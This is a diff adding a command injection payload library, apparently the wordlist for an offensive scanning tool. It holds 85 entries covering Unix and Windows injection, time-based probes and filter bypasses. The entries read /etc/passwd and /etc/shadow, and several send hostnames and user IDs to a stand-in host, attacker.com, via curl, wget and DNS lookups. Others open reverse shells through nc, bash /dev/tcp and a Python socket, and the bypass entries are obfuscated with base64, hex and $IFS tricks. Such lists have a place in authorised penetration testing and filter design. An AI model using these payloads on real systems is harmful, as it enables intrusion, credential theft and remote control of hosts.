@@ -1,0 +1,107 @@
+# ======================================================
+# CMDi Payloads - Command Injection Attack Library
+# Description: OS command injection payloads for basic, blind/oob, Windows, chained, time-based, filter bypass
+# Count: 85 payloads
+# Usage: qaher -target URL -payload payloads/cmdi.txt -type cmdi
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|platform|severity
+
+# ========== Basic Injection (20) ==========
+;id|basic|nix|high
+;whoami|basic|nix|high
+;cat /etc/passwd|basic|nix|critical
+|id|basic|unix|high
+|whoami|basic|unix|high
+||id|basic|unix|medium
+|cat /etc/passwd|basic|unix|critical
+$(id)|basic|subshell|high
+$(whoami)|basic|subshell|high
+$(cat /etc/passwd)|basic|subshell|critical
+`id`|basic|backtick|high
+`whoami`|basic|backtick|high
+`cat /etc/passwd`|basic|backtick|critical
+&id&|basic|ampersand|high
+&whoami&|basic|ampersand|high
+&&id|basic|double_ampersand|high
+&&whoami|basic|double_ampersand|high
+';id;'|basic|semicolon_quoted|high
+';cat /etc/passwd;'|basic|semicolon_quoted|critical
+|/usr/bin/id|basic|full_path|high
+
+# ========== Blind / Out-of-Band (15) ==========
+;ping -c 10 attacker.com|blind_oob|ping|critical
+|nslookup attacker.com|blind_oob|nslookup|critical
+`nslookup attacker.com`|blind_oob|nslookup_bt|critical
+$(nslookup attacker.com)|blind_oob|nslookup_sub|critical
+;curl http://attacker.com/$(whoami)|blind_oob|curl_exfil|critical
+|curl http://attacker.com/$(hostname)|blind_oob|curl_hostname|critical
+`curl http://attacker.com/$(id)`|blind_oob|curl_id|critical
+;wget http://attacker.com/$(cat /etc/hostname)|blind_oob|wget_exfil|critical
+;nc -e /bin/sh attacker.com 4444|blind_oob|nc_reverse|critical
+bash -i >& /dev/tcp/attacker.com/4444 0>&1|blind_oob|bash_reverse|critical
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("attacker.com",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"])'|blind_oob|python_reverse|critical
+;dig @attacker.com $(whoami).burpcollaborator.net|blind_oob|dns_exfil|critical
+|nslookup $(whoami).attacker.com|blind_oob|nslookup_exfil|critical
+;python3 -c "import urllib.request;urllib.request.urlopen('http://attacker.com/'+__import__('os').popen('id').read().strip())"|blind_oob|python_urllib|critical
+;php -r "file_get_contents('http://attacker.com/'.shell_exec('id'));"|blind_oob|php_exfil|critical
+
+# ========== Windows Specific (15) ==========
+&whoami&|windows|cmd|high
+|dir|windows|cmd|high
+&dir&|windows|cmd|high
+&&whoami|windows|cmd_chain|high
+||whoami|windows|cmd_or|high
+;whoami;|windows|cmd_semi|high
+%0awhoami%0a|windows|newline|high
+%0Awhoami%0A|windows|newline_upper|high
+%0d%0awhoami%0d%0a|windows|crlf|high
+|type C:\Windows\win.ini|windows|read_winini|high
+&ipconfig&|windows|ipconfig|medium
+&systeminfo&|windows|systeminfo|medium
+&ver&|windows|ver|medium
+&net user&|windows|net_user|high
+&net localgroup administrators&|windows|admin_group|high
+
+# ========== Chained (10) ==========
+;id;whoami;uname -a;hostname|chained|basic|high
+;id|whoami|hostname|chained|pipe_chain|high
+&id&whoami&hostname&|chained|amp_chain|high
+$(id)$(whoami)$(hostname)|chained|subshell_chain|high
+`id``whoami``hostname`|chained|bt_chain|high
+;cat /etc/passwd;cat /etc/shadow;uname -a|chained|file_chain|critical
+||id||whoami||hostname|chained|or_chain|high
+;id && whoami && hostname|chained|and_chain|high
+;id;cat /etc/passwd;whoami;|chained|mixed_chain|critical
+|id|whoami|cat /etc/passwd|chained|pipe_file|critical
+
+# ========== Time-Based (10) ==========
+;sleep 5|time_based|sleep|high
+|sleep 5|time_based|sleep_pipe|high
+$(sleep 5)|time_based|sleep_subshell|high
+`sleep 5`|time_based|sleep_backtick|high
+&sleep 5&|time_based|sleep_amp|high
+&&sleep 5|time_based|sleep_and|high
+||sleep 5|time_based|sleep_or|high
+|ping -c 10 127.0.0.1|time_based|ping_delay|high
+|ping -n 10 127.0.0.1|time_based|ping_win|high
+;timeout 5|time_based|timeout|high
+
+# ========== Filter Bypass (10) ==========
+cat$IFS/etc/passwd|bypass|ifs|critical
+c'at' /etc/passwd|bypass|quotes|critical
+c"at" /etc/passwd|bypass|dbl_quotes|critical
+who$@ami|bypass|special_char|high
+ca\t /etc/passwd|bypass|backslash|critical
+/???/??? /???/??????|bypass|wildcard|critical
+/???/???$IFS/???/??????|bypass|wildcard_ifs|critical
+cat${IFS}/etc${IFS}/passwd|bypass|ifs_var|critical
+$(printf '\x63\x61\x74') /etc/passwd|bypass|hex_printf|critical
+`echo 'Y2F0IC9ldGMvcGFzc3dk' | base64 -d`|bypass|base64_exec|critical
+
+# ========== Additional (5) ==========
+';s&&leep 5;#|bypass|char_insertion|high
+|$u$u$u$uid|bypass|param_expansion|high
+;{id,};|bypass|brace_expansion|high
+|a=l;b=i;c=d;$a$b$c|bypass|concat|high
+;echo$U$U$U$U$U$U$UID|bypass|uid_expansion|high
